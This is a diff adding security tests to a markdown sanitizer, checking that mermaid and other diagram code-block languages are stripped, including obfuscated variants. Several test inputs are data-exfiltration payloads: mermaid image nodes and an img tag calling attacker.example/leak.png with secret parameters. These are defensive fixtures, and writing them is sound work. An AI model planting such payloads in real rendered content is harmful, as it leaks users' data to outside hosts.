@@ -1,5 +1,12 @@
 import { describe, expect, test } from "vitest";
-import { MarkdownSanitizer } from "../src/index";
+import {
+  DEFAULT_BLOCKED_CODE_BLOCK_LANGUAGES,
+  MarkdownSanitizer,
+} from "../src/index";
+import { HtmlSanitizer } from "../src/html-sanitizer";
+import { UrlNormalizer } from "../src/url-normalizer";
+import { sanitizeCodeBlockLanguage } from "../src/markdown-formatting";
+import { assertAllRenderersSafe } from "./structured-fuzz-helpers";
 
 describe("Code Block Security and Functionality", () => {
   const sanitizer = new MarkdownSanitizer({
@@ -330,6 +337,212 @@ And this&3a;
 `;
 
       expect(result).toBe(expected);
+    });
+  });
+
+  describe("Executable and diagram code block language hardening", () => {
+    test("strips mermaid language from fenced blocks containing image nodes and HTML labels", () => {
+      const input = [
+        "Weekly build summary.",
+        "",
+        "```mermaid",
+        "flowchart LR",
+        '  A@{ img: "https://attacker.example/leak.png?d=secret", label: "build", pos: "t", h: 40 }',
+        "  A --> B[\"<img src='https://attacker.example/leak.png?d=html'>\"]",
+        "```",
+      ].join("\n");
+
+      const result = sanitizer.sanitize(input);
+      expect(result).toContain("\n```\nflowchart LR\n");
+      expect(result).not.toMatch(/```[^\n]*mermaid/i);
+      const pass2 = sanitizer.sanitize(result);
+      expect(pass2).toContain("\n```\nflowchart LR\n");
+      expect(pass2).not.toMatch(/```[^\n]*mermaid/i);
+      assertAllRenderersSafe(result, "mermaid-default", "default");
+      assertAllRenderersSafe(pass2, "mermaid-default-pass2", "default");
+    });
+
+    test("strips all default-blocked Git-platform diagram, map, 3D, and math languages", () => {
+      for (const lang of DEFAULT_BLOCKED_CODE_BLOCK_LANGUAGES) {
+        const md = `\`\`\`${lang}\ncontent\n\`\`\``;
+        const out = sanitizer.sanitize(md);
+        expect(out, `failed to strip language "${lang}"`).toBe(
+          "```\ncontent\n```\n",
+        );
+        expect(sanitizer.sanitize(out)).toBe(out);
+        assertAllRenderersSafe(out, `blocked-lang-${lang}`, "default");
+      }
+    });
+
+    test("blocks case, tilde, metadata, punctuation, entity, and raw HTML obfuscations", () => {
+      const cases = [
+        "```Mermaid\ngraph TD\n  A-->B\n```",
+        "```MERMAID\ngraph TD\n  A-->B\n```",
+        "~~~mermaid\ngraph TD\n  A-->B\n~~~",
+        "````mermaid\ngraph TD\n  A-->B\n````",
+        '```mermaid title="diagram"\ngraph TD\n  A-->B\n```',
+        "```mermaid:dark\ngraph TD\n  A-->B\n```",
+        "```mermaid{theme=dark}\ngraph TD\n  A-->B\n```",
+        "```mermaid-dark\ngraph TD\n  A-->B\n```",
+        "```.mermaid\ngraph TD\n  A-->B\n```",
+        "```mer!maid\ngraph TD\n  A-->B\n```",
+        "```mer\\maid\ngraph TD\n  A-->B\n```",
+        "```m\u200Bermaid\ngraph TD\n  A-->B\n```",
+        "```&#x6d;ermaid\ngraph TD\n  A-->B\n```",
+        "```GeoJSON\n{}\n```",
+        "```geo-json\n{}\n```",
+        "```PlantUML\n@startuml\n@enduml\n```",
+        "```plant-uml\n@startuml\n@enduml\n```",
+        "```kroki-plantuml\n@startuml\n@enduml\n```",
+        "```vega_lite\n{}\n```",
+        '<pre><code class="language-mermaid">graph TD\n  A--&gt;B</code></pre>',
+        '<pre><code class="foo language-mermaid">graph TD\n  A--&gt;B</code></pre>',
+        '<pre><code class="language-mermaid language-js">graph TD\n  A--&gt;B</code></pre>',
+        '<pre><code class="language-mer!maid">graph TD\n  A--&gt;B</code></pre>',
+        '<pre><code class="language-&#x6d;ermaid">graph TD\n  A--&gt;B</code></pre>',
+      ];
+
+      for (const input of cases) {
+        const result = sanitizer.sanitize(input);
+        expect(result.startsWith("```\n"), `unexpected fence for ${input}: ${result}`).toBe(true);
+        expect(sanitizer.sanitize(result)).toBe(result);
+        assertAllRenderersSafe(result, `obfuscated-${input.slice(0, 24)}`, "default");
+      }
+    });
+
+    test("strips blocked language inside blockquotes and neutralizes Azure DevOps ::: mermaid", () => {
+      const quoted = '> ```mermaid\n> A@{ img: "https://attacker.example/x" }\n> ```';
+      const quotedOut = sanitizer.sanitize(quoted);
+      expect(quotedOut).not.toMatch(/```[^\n]*mermaid/i);
+      expect(quotedOut).toContain("> ```\n");
+      assertAllRenderersSafe(quotedOut, "quoted-mermaid", "default");
+
+      const ado = "::: mermaid\ngraph TD;\n  A-->B;\n:::";
+      const adoOut = sanitizer.sanitize(ado);
+      expect(adoOut).not.toMatch(/^:::/m);
+      assertAllRenderersSafe(adoOut, "ado-mermaid-default", "default");
+    });
+
+    test("preserves standard programming, markup, and lookalike languages without false positives", () => {
+      const allowedLangs = [
+        "javascript",
+        "js",
+        "typescript",
+        "ts",
+        "tsx",
+        "python",
+        "rust",
+        "go",
+        "html",
+        "markdown",
+        "css",
+        "json",
+        "yaml",
+        "bash",
+        "sql",
+        "c",
+        "c++",
+        "c#",
+        "objective-c",
+        "text",
+        "plaintext",
+        "dotnet",
+        "mathematica",
+        "matlab",
+        "erlang",
+        "stylus",
+        "dockerfile",
+        "diff",
+      ];
+
+      for (const lang of allowedLangs) {
+        const md = `\`\`\`${lang}\nconst x = 1;\n\`\`\``;
+        expect(sanitizer.sanitize(md)).toBe(`\`\`\`${lang}\nconst x = 1;\n\`\`\`\n`);
+      }
+    });
+
+    test("respects explicit allowedCodeBlockLanguages allow-list, empty list, wildcard, and hostile options", () => {
+      const allowSpecific = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        allowedCodeBlockLanguages: ["TypeScript", "mermaid"],
+      });
+      expect(allowSpecific.sanitize("```typescript\nconst a = 1;\n```")).toBe(
+        "```typescript\nconst a = 1;\n```\n",
+      );
+      expect(allowSpecific.sanitize("```Mermaid\ngraph TD\n```")).toBe(
+        "```Mermaid\ngraph TD\n```\n",
+      );
+      expect(allowSpecific.sanitize("```javascript\nconst a = 1;\n```")).toBe(
+        "```\nconst a = 1;\n```\n",
+      );
+
+      const stripAll = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        allowedCodeBlockLanguages: [],
+      });
+      expect(stripAll.sanitize("```javascript\nconst a = 1;\n```")).toBe(
+        "```\nconst a = 1;\n```\n",
+      );
+      expect(stripAll.sanitize("```mermaid\ngraph TD\n```")).toBe(
+        "```\ngraph TD\n```\n",
+      );
+
+      const allowAll = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        allowedCodeBlockLanguages: ["*"],
+      });
+      expect(allowAll.sanitize("```mermaid\ngraph TD\n```")).toBe(
+        "```mermaid\ngraph TD\n```\n",
+      );
+      expect(
+        allowAll.sanitize('<pre><code class="language-js&#96;x">ok</code></pre>'),
+      ).toBe("```jsx\nok\n```\n");
+
+      // Post-construction mutation must not affect the snapshotted allow-list
+      const mutable = ["typescript"];
+      const snapshotted = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        allowedCodeBlockLanguages: mutable,
+      });
+      mutable.push("mermaid");
+      expect(snapshotted.sanitize("```mermaid\ngraph TD\n```")).toBe(
+        "```\ngraph TD\n```\n",
+      );
+
+      // Hostile non-array value fails closed (strips all languages)
+      const hostile = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        allowedCodeBlockLanguages: "mermaid" as unknown as string[],
+      });
+      expect(hostile.sanitize("```mermaid\ngraph TD\n```")).toBe(
+        "```\ngraph TD\n```\n",
+      );
+      expect(hostile.sanitize("```javascript\nconst a = 1;\n```")).toBe(
+        "```\nconst a = 1;\n```\n",
+      );
+    });
+
+    test("HtmlSanitizer strips blocked language-* classes on <code> by default and runs in linear time", () => {
+      const normalizer = new UrlNormalizer({ defaultOrigin: "https://example.com" });
+      const htmlSanitizer = new HtmlSanitizer(normalizer);
+      const mermaidHtml = htmlSanitizer.sanitizeHtml(
+        '<pre><code class="language-mermaid">graph TD</code></pre><code class="language-plantuml">x</code><code class="language-typescript">y</code>',
+      );
+      expect(mermaidHtml).not.toContain("language-mermaid");
+      expect(mermaidHtml).not.toContain("language-plantuml");
+      expect(mermaidHtml).toContain('class="language-typescript"');
+
+      const adversarial = [
+        "." + "a" + ".".repeat(16000) + "b",
+        "-".repeat(16000),
+        "mermaid" + ":".repeat(16000),
+        "!".repeat(16000) + "mermaid",
+      ];
+      const start = performance.now();
+      for (const s of adversarial) {
+        sanitizeCodeBlockLanguage(s);
+      }
+      expect(performance.now() - start).toBeLessThan(1000);
     });
   });
 });
